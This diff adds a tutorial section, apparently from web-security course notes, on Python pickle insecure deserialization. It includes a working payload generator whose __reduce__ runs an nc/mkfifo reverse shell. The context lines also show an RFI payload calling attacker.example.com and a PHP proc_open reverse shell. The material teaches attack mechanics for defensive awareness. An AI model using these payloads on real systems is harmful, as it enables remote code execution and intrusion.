@@ -386,6 +386,78 @@ Payload: `http://example.com/?file=http://attacker.example.com/evil.php`
     $proc = proc_open("/bin/sh -i", array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);
 ?>
 ```  
+# Python Insecure Deserialization / `pickle` module
+
+We looked at so much PHP vulnerabilities in this session, but you shouldn't be left with the impression that PHP is the only vulnerable language to such attacks. In this section we will approach an insecure object deserialization in a Python web application.  
+  
+## Python `pickle`
+
+In Python, the `pickle` module lets you serialize and deserialize data. Essentially, this means that you can convert a Python object into a stream of bytes and then reconstruct it (including the object’s internal structure) later in a different process or environment by loading that stream of bytes.  
+  
+When consulting the Python docs for pickle one cannot miss the following warning:  
+  
+**`Warning: The pickle module is not secure. Only unpickle data you trust.`**  
+  
+Let's have a look at how `pickle` handles your data. In Python you can serialize objects by using `pickle.dumps()`:  
+  
+```python
+import pickle
+pickle.dumps(['pickle', 'me', 1, 2, 3])
+```
+  
+The pickled representation we’re getting back from dumps will look like this:  
+  
+`b'\x80\x04\x95\x19\x00\x00\x00\x00\x00\x00\x00]\x94(\x8c\x06pickle\x94\x8c\x02me\x94K\x01K\x02K\x03e.`  
+  
+And now reading the serialized data back in...  
+  
+```python
+import pickle
+pickle.loads(b'\x80\x04\x95\x19\x00\x00\x00\x00\x00\x00\x00]\x94(\x8c\x06pickle\x94\x8c\x02me\x94K\x01K\x02K\x03e.')
+```
+  
+...will give us our list object back:  
+  
+```python
+['pickle', 'me', 1, 2, 3]
+```
+  
+What is actually happening behind the scenes is that the byte-stream created by dumps contains opcodes that are then one-by-one executed as soon as we load the pickle back in.  
+  
+Not every object can be serialized (e.g. file handles) and pickling and unpickling certain objects (like functions or classes) comes with restrictions. The Python docs give you a good overview what can and cannot be pickled.  
+  
+While in most cases you don’t need to do anything special to make an object “picklable”, pickle still allows you to define a custom behavior for the pickling process for your class instances.  
+  
+Reading a bit further down in the docs we can see that implementing __reduce__ is exactly what we would need to get code execution, when viewed from an attacker’s perspective:  
+  
+> The __reduce__() method takes no argument and shall return either a string or preferably a tuple (the returned object is often referred to as the “reduce value”). [...] When a tuple is returned, it must be between two and six items long. Optional items can either be omitted, or None can be provided as their value. The semantics of each item are in order:
+
+> A callable object that will be called to create the initial version of the object.
+> A tuple of arguments for the callable object. An empty tuple must be given if the callable does not accept any argument. [...] 
+  
+So by implementing `__reduce__` in a class which instances we are going to pickle, we can give the pickling process a callable plus some arguments to run. While intended for reconstructing objects, we can abuse this for getting our own reverse shell code executed.  
+  
+A sample payload generator which opens a reverse shell can be analyzed below:  
+  
+```python
+import pickle
+import base64
+import os
+
+
+class RCE:
+    def __reduce__(self):
+        cmd = ('rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | '
+               '/bin/sh -i 2>&1 | nc 127.0.0.1 1234 > /tmp/f')
+        return os.system, (cmd,)
+
+
+if __name__ == '__main__':
+    pickled = pickle.dumps(RCE())
+    print(base64.urlsafe_b64encode(pickled))
+```
+  
+This code will generate a reverse shell, which opens the possibility of **RCE** on the target machine. Again, it's one of the most dangerous vulnerabilities for a web application, whatever the programming language was chosen for the back-end (be it **PHP**, **Python**, **JavaScript**, **Ruby**, etc.), and the programmer should be aware and protect it against malicious actors. Also, always research the functions and modules used inside your application to prevent such vulnerabilities.  
   
 # Wrap-up
 
